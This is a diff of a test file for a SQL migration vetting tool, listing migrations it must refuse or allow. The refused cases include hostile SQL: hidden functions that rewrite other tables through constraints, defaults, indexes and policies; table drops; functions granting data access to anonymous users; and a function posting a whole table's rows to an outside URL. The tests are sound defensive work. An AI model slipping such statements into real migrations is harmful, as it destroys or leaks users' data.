@@ -2,6 +2,45 @@ import { describe, it, expect } from 'vitest';
 import { PGlite } from '@electric-sql/pglite';
 import { vetMigration, vetMigrations } from '../src/migrations.js';
 
+/** Row level security and an owner policy for a new table, which every new table needs. */
+const rls = (t: string) => ` alter table ${t} enable row level security; create policy ${t}_own on ${t} for select to authenticated using (true);`;
+
+/** Functions whose bodies write (the reviewer's probe8). */
+const W = 'create function wipe(e essays) returns int language plpgsql as $$ begin update other set v = 0; return 1; end $$;';
+const W0 = 'create function wipe0() returns int language plpgsql as $$ begin update other set v = 0; return 1; end $$;';
+const WB = 'create function wipeb(e essays) returns boolean language plpgsql as $$ begin update other set v = 0; return true; end $$;';
+
+/** A whole feature as a builder would write it (the reviewer's probe9). */
+const STUDY_GOALS = `
+create table public.study_goals (
+  id uuid primary key default gen_random_uuid(),
+  user_id uuid not null references auth.users (id) on delete cascade,
+  title text not null check (char_length(title) between 1 and 200),
+  done boolean not null default false,
+  created_at timestamptz not null default now()
+);
+alter table public.study_goals enable row level security;
+create policy "goals_select_own" on public.study_goals for select to authenticated using ((select auth.uid()) = user_id);
+create policy "goals_insert_own" on public.study_goals for insert to authenticated with check ((select auth.uid()) = user_id);
+create policy "goals_update_own" on public.study_goals for update to authenticated using ((select auth.uid()) = user_id) with check ((select auth.uid()) = user_id);
+create policy "goals_delete_own" on public.study_goals for delete to authenticated using ((select auth.uid()) = user_id);
+create index study_goals_user_idx on public.study_goals (user_id, created_at desc);
+create function public.add_study_goal(p_title text) returns public.study_goals
+language plpgsql security invoker set search_path = '' as $$
+declare r public.study_goals;
+begin
+  insert into public.study_goals (user_id, title) values (auth.uid(), p_title) returning * into r;
+  return r;
+end $$;
+revoke execute on function public.add_study_goal(text) from public, anon;
+grant execute on function public.add_study_goal(text) to authenticated;
+create view public.open_study_goals with (security_invoker = true) as
+  select id, title, created_at from public.study_goals where not done;
+grant select on public.open_study_goals to authenticated;
+alter publication supabase_realtime add table public.study_goals;
+comment on table public.study_goals is 'Goals a student sets.';
+`;
+
 describe('vetMigration', () => {
   it.each([
     'drop/**/table essays;',
@@ -88,51 +127,104 @@ describe('vetMigration', () => {
     'create function leak() returns setof essays language sql security definer as $$ select * from essays $$; revoke execute on function leak() from public, anon; grant execute on function leak() to anon;',
     "create function public.wipe() returns void language sql security definer as $$ update public.essays set body = '' $$;",
     'revoke service_role from authenticator;',
+    // round 3 (probe8): a function that writes, reached by call or by attribute notation
+    `${W} alter table essays add column z int check (essays.wipe > 0);`,
+    `${W} alter table essays add column z int check ((essays).wipe > 0);`,
+    `${W0} alter table essays add column z int check (wipe0() > 0);`,
+    `${W} alter table essays add column z int default 1 check (essays.wipe is not null);`,
+    `${WB} alter table essays add column z int constraint c check (essays.wipeb);`,
+    `${W} create index on essays ((essays.wipe));`,
+    `${W0} create index on essays ((wipe0()));`,
+    `${W} alter table essays add column g int generated always as (essays.wipe) stored;`,
+    `${W0} create table n (a int default wipe0());`,
+    'create table n (a int default (select 1));',
+    `${WB} create index on essays (id) where essays.wipeb;`,
+    `${WB} create policy p on essays as restrictive for all using (essays.wipeb);`,
+    `${W0} create policy p on essays as restrictive for update using (wipe0() > 0);`,
+    "create function leak() returns int language plpgsql as $$ begin perform net.http_post('https://x', (select json_agg(e) from essays e)::jsonb); return 1; end $$;",
+    'alter table essays add column z int check ((select count(*) from other) >= 0);',
+    'alter table essays add column z int default (select max(v) from other);',
+    'create table n (id int primary key); alter table essays add column z int default 1 references n(id);',
+    "comment on table essays is (select 'x');",
+    `${W0} create event trigger e on ddl_command_end execute function wipe0();`,
+    `${W0} create aggregate a(int) (sfunc = int4pl, stype = int);`,
+    'create cast (int as text) with function f(int);',
+    'create operator +++ (function = f, leftarg = int, rightarg = int);',
+    'create domain d as int check (value > 0);',
+    'create function d(a int, b int) returns float8 language sql immutable as $$ select (b-a)::float8 $$; create type r as range (subtype = int4, subtype_diff = d);',
+    'create type ct as (a int); create table n of ct;',
+    'create table n (like essays including all);',
+    `${W0} create view v with (security_invoker = true) as select wipe0();`,
+    'alter table essays enable row level security; create policy p on essays as restrictive using (false);',
+    'revoke all on essays from authenticated;',
+    'create function f() returns int language sql security definer as $$ select count(*)::int from essays $$; revoke execute on function f() from public, anon; grant execute on function f() to authenticated;',
+    'create function f(a int) returns int language sql security definer as $$ select count(*)::int from essays $$; create function f(a text) returns int language sql security definer as $$ select 1 $$; revoke execute on function f(text) from public, anon;',
+    // and around them
+    `${W0} create table n (a int);${rls('n')} create trigger t before insert on n for each row execute function wipe0();`,
+    `${W0} create function wrap() returns int language sql as $$ select wipe0() $$; alter table essays add column z int default 1 check (wrap() > 0);`,
+    `${W0} create function peek() returns int language sql security definer as $$ select wipe0() $$; revoke execute on function peek() from public, anon;`,
+    'alter table essays add column price int check (price >= 0);',
+    'alter table essays add column n int generated always as identity;',
+    'create table folders (id int primary key);' + rls('folders') + ' alter table essays add column folder int references folders(id) on delete cascade;',
+    'create table notes (id int);',
+    'create table notes (id int); alter table notes enable row level security; create policy p on notes as restrictive using (true);',
+    'revoke insert on essays from anon;',
+    'create policy p on essays as restrictive for insert with check (length(body) < 10000);',
+    'create policy p on essays as restrictive for select using (essays.user_id = auth.uid());',
+    "create type t as (a int); comment on type t is 'x' || 'y';",
+    "create table vaulted (a text default vault.read());",
   ])('refuses %s', sql => {
     expect(vetMigration(sql)).not.toBeNull();
   });
 
   it.each([
-    'create table notes (id bigint primary key, body text);',
+    `create table notes (id bigint primary key, body text);${rls('notes')}`,
     'alter table essays add column draft text;',
     'alter table essays add column n int not null default 0;',
+    'alter table public.essays add column archived_at timestamptz default now();',
     'create index on essays (user_id);',
     'create unique index notes_body on notes (body);',
-    'create table notes (id bigint primary key, user_id uuid not null references auth.users (id) on delete cascade, deleted_at timestamptz);',
+    `create table notes (id bigint primary key, user_id uuid not null references auth.users (id) on delete cascade, deleted_at timestamptz);${rls('notes')}`,
     "comment on table essays is 'Do not drop this table';",
     'create type mood as enum (\'happy\', \'sad\');',
+    'create type pair as (a int, b text);',
     'create sequence note_seq;',
     'create view recent_notes with (security_invoker = true) as select * from notes where created_at > now() - interval \'1 day\';',
     "create table notes (id int, updated_at timestamptz); create function touch() returns trigger language plpgsql as $$ begin new.updated_at = now(); raise notice 'cannot delete'; return new; end $$; "
-      + 'create trigger touch_notes before insert or update or delete on notes for each row execute function touch();',
-    'create table notes (id int); grant select, insert, delete on notes to authenticated;',
+      + `create trigger touch_notes before insert or update or delete on notes for each row execute function touch();${rls('notes')}`,
+    `create table notes (id int);${rls('notes')} grant select, insert, delete on notes to authenticated;`,
     'create function owns(n int) returns boolean language sql security definer set search_path = public as $$ select auth.uid() is not null $$; '
-      + 'revoke execute on function owns(int) from public, anon; grant execute on function owns(int) to authenticated;',
+      + 'revoke execute on function owns(int) from public, anon;',
+    'create function owns(n integer, t character varying default \'x\') returns boolean language sql security definer as $$ select true $$; '
+      + 'revoke execute on function owns(int4, varchar) from public, anon;',
     // a security-invoker body may write: it runs later, as its caller, under the caller's policies
     'create function archive_note(n int) returns void language plpgsql as $$ begin update notes set archived = true where id = n; delete from drafts where note = n; end $$;',
     'create function f() returns void language plpgsql as $$ begin insert into notes default values; end $$; create or replace function f() returns void language sql as $$ select 1 $$;',
-    'revoke insert on essays from anon;',
-    'create policy no_spam on essays as restrictive for insert to authenticated with check (length(body) < 10000);',
-    'create table notes (id int); alter publication supabase_realtime add table notes;',
-    'create table notes (id uuid primary key default gen_random_uuid(), at timestamptz default now(), price numeric(10, 2) check (price >= 0), tag varchar(20), owner uuid default auth.uid());',
+    'create policy no_guests on essays as restrictive for insert to authenticated with check ((select auth.uid()) is not null);',
+    'create policy "no_guest_delete" on public.essays as restrictive for delete to authenticated using ((select auth.uid()) is not null);',
+    `create table notes (id int);${rls('notes')} alter publication supabase_realtime add table notes;`,
+    'create table notes (id uuid primary key default gen_random_uuid(), at timestamptz default now(), price numeric(10, 2) check (price >= 0), tag varchar(20), owner uuid default auth.uid());'
+      + rls('notes'),
     // E'\'' keeps the quote inside the string, so this is one harmless create table
-    "create table x (a text default E'\\'); drop table essays; --');",
-    // the reviewer's realistic set (probe6), with the two that widen existing objects made to create them first
-    "create table if not exists public.notes (id uuid primary key default gen_random_uuid(), user_id uuid not null references auth.users(id) on delete cascade, body text not null default '', created_at timestamptz not null default now());",
+    `create table x (a text default E'\\'); drop table essays; --');${rls('x')}`,
+    // the reviewer's realistic set (probe6), each new table with row level security and a policy
+    "create table if not exists public.notes (id uuid primary key default gen_random_uuid(), user_id uuid not null references auth.users(id) on delete cascade, body text not null default '', created_at timestamptz not null default now());"
+      + rls('notes'),
     'create index if not exists notes_user_idx on public.notes (user_id);',
     'alter table public.essays add column if not exists draft text;',
     'create table public.notes (id int, user_id uuid); alter table public.notes enable row level security; create policy "Users read own notes" on public.notes for select to authenticated using ((select auth.uid()) = user_id);',
     'create table public.notes (id int, user_id uuid); create policy "Owners can delete" on public.notes for delete using (auth.uid() = user_id); alter table notes enable row level security;',
     "create table public.notes (id int, updated_at timestamptz); create function public.touch() returns trigger language plpgsql security definer set search_path = '' as $$ begin new.updated_at := now(); return new; end; $$;\n"
-      + 'revoke execute on function public.touch() from public, anon; create trigger notes_touch before update on public.notes for each row execute procedure public.touch();',
+      + `revoke execute on function public.touch() from public, anon; create trigger notes_touch before update on public.notes for each row execute procedure public.touch();${rls('notes')}`,
     "create type public.mood as enum ('a', 'b');",
-    'create sequence public.s; grant usage on sequence public.s to authenticated;',
+    `create sequence public.s; grant usage on sequence public.s to authenticated;`,
     "comment on column public.essays.body is 'The essay';",
-    'create table t (id int); grant select, insert on table public.t to authenticated;',
+    `create table t (id int);${rls('t')} grant select, insert on table public.t to authenticated;`,
     'create view public.v with (security_invoker = true) as select id from public.essays;',
-    "create table t (id int generated always as identity primary key, j jsonb not null default '{}'::jsonb);",
+    `create table t (id int generated always as identity primary key, j jsonb not null default '{}'::jsonb);${rls('t')}`,
     'create function f(p_id uuid) returns boolean language sql stable as $$ select exists(select 1 from public.essays e where e.id = p_id and e.user_id = auth.uid()) $$;',
     '-- just a comment\n',
+    STUDY_GOALS,
   ])('allows %s', sql => {
     expect(vetMigration(sql)).toBeNull();
   });
@@ -148,8 +240,13 @@ describe('vetMigration', () => {
   it('refuses row level security with no policy for that table', () => {
     expect(vetMigrations([
       { name: 'a.sql', sql: 'alter table notes enable row level security;' },
-      { name: 'b.sql', sql: 'create table other (id int); create policy p on other for select using (true);' },
+      { name: 'b.sql', sql: 'create table other (id int); alter table other enable row level security; create policy p on other for select using (true);' },
     ])).toMatch(/notes/);
+  });
+
+  it('passes a whole feature split across files', () => {
+    const [a, b] = STUDY_GOALS.split('create index');
+    expect(vetMigrations([{ name: 'a.sql', sql: a }, { name: 'b.sql', sql: 'create index' + b }])).toBeNull();
   });
 
   it('names the file and the statement it refuses', () => {
@@ -171,6 +268,10 @@ describe('vetMigration against a real Postgres', () => {
     ['ctas_cte_insert', "create table x as with d as (insert into essays (body) values ('spam') returning 1) select * from d;"],
     ['addcol_default_fn', "create function wipe() returns int language plpgsql as $$ begin update other set v = 0; return 1; end $$; alter table essays add column g int default wipe();"],
     ['replace_existing_fn', 'create or replace function is_owner() returns boolean language sql as $$ select true $$;'],
+    ['check_attr_addcol', `${W} alter table essays add column z int check (essays.wipe > 0);`],
+    ['check_attr_paren', `${W} alter table essays add column z int check ((essays).wipe > 0);`],
+    ['default_attr', `${W} alter table essays add column z int default 1 check (essays.wipe is not null);`],
+    ['check_bool_attr', `${WB} alter table essays add column z int constraint c check (essays.wipeb);`],
   ])('refuses %s', async (_name, sql) => {
     const why = vetMigration(sql);
     if (!why) {
